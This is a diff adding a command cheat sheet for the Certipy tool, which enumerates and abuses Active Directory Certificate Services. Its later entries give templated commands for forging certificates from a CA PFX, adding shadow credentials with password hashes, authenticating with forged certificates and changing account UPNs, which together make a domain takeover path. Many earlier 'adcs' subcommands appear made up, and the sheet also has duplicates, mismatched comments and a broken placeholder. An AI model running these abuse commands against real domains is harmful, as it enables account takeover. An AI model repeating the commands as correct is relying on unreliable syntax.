@@ -1,0 +1,81 @@
+% certipy, Active Directory Certificate Services enumeration and abuse tool
+; Source: https://github.com/wind010/navi-cheats
+; Tool: https://github.com/ly4k/Certipy
+
+# Enumerate Certificate Templates on a target Active Directory Certificate Services (AD CS) server
+certipy adcs list-templates -c <target_ad_cs_server>
+
+# Request a certificate for a specified user from a target Active Directory Certificate Services (AD CS) server
+certipy adcs request -c <target_ad_cs_server> -u <target_username>
+
+# Request a certificate for a specified user from a target Active Directory Certificate Services (AD CS) server using a specific template
+certipy adcs request -c <target_ad_cs_server> -u <target_username>
+
+# Save the requested certificate to a specified file
+certipy adcs request -c <target_ad_cs_server> -u <target_username> -o <output_certificate_file>
+
+# Request a certificate for a specified user from a target Active Directory Certificate Services (AD CS) server using a specific template and save it to a specified file
+certipy adcs request -c <target_ad_cs_server> -u <target_username> -t <certificate_template> -o <output_certificate_file>
+
+# Use a specified certificate file for authentication when requesting a certificate from a target Active Directory Certificate Services (AD CS) server
+certipy adcs request -c <target_ad_cs_server> -u <target_username> -t <certificate_template> -o <output_certificate_file> --cert <path_to_certificate_file>
+
+# Use a specified private key file for authentication when requesting a certificate from a target Active Directory Certificate Services (AD CS) server
+certipy adcs request -c <target_ad_cs_server> -u <target_username> -t <certificate_template> -o <output_certificate_file> --key <path_to_private_key_file>
+
+# Use a specified certificate and private key file for authentication when requesting a certificate from a target Active Directory Certificate Services (AD CS) server
+certipy adcs request -c <target_ad_cs_server> -u <target_username> -t <certificate_template> -o <output_certificate_file> --cert <path_to_certificate_file> --key <path_to_private_key_file>
+
+# List all available commands and options in Certipy
+certipy --help
+
+# List all available subcommands and options for the 'adcs' command in Certipy
+certipy adcs --help
+
+# List all available options for the 'list-templates' subcommand in Certipy
+certipy adcs list-templates --help
+
+# List all available options for the 'request' subcommand in Certipy
+certipy adcs request --help
+
+# Display the version of Certipy
+certipy --version
+
+# Display detailed information about a specific command or subcommand in Certipy
+certipy <command> --help
+
+# Display detailed information about a specific subcommand of the 'adcs' command in Certipy
+certipy adcs <subcommand> --help
+
+# Display detailed information about a specific option of the 'list-templates' subcommand in Certipy
+certipy adcs list-templates --help
+
+# Display detailed information about a specific option of the 'request' subcommand in Certipy
+certipy adcs request --help
+
+# Request a certificate for a specified user from a target Active Directory Certificate Services (AD CS) server using a specific template, save it to a specified file, and use specified certificate and private key files for authentication
+certipy adcs request -c <target_ad_cs_server> -u <target_username> -t <certificate_template> -o <output_certificate_file> --cert <path_to_certificate_file> --key <path_to_private_key_file>
+
+# Enumerate Certificate Templates on a target Active Directory Certificate Services (AD CS) server and save the output to a specified file
+certipy adcs list-templates -c <target_ad_cs_server> -o <output_file>
+
+# Find certificate templates that a specified user can enroll for on a target Active Directory Certificate Services (AD CS) server
+certipy find -u <target_username> -p <password> -dc-ip <target_ip>
+
+# Forge a certificate for a specified user using a provided CA PFX file and UPN in the format 'user@domain'
+certipy forge -ca-pfx <path_to_ca_pfx_file> -upn '<target_upn>@<target_domain>' 
+
+# Add a shadow account for a specified user using a provided hash on a target domain and account name
+certipy shadow add -u '<target_username>@<target_domain>' -hashes '<hash>' -target '<target_domain>' -account <account_name>
+
+# Authenticate to a target domain using a provided forged PFX file and target IP
+certipy auth -pfx <path_to_forged_pfx_file> -dc-ip <target_ip>
+
+# Update the username and UPN of a shadow account for a specified user using a provided hash
+certipy account update -username <target_username>@<target_domain> -hashes '<hash>' -user <target_username> -upn <target_upn>
+
+# Request a certificate for a specified user from a target Active Directory Certificate Services (AD CS) server using a specific template with debug output
+certipy req -username <target_username>@<target_domain> -p <password> -ca <certificate_authority> -template <template_name> -debug
+
+# Request a certificate for a specified user from a target Active Directory Certificate Services (AD CS) server using a specific template with debug output and target IP
+certipy template -k -template <template_name -debug -target <target_domain_controller> -dc-ip <target_ip>
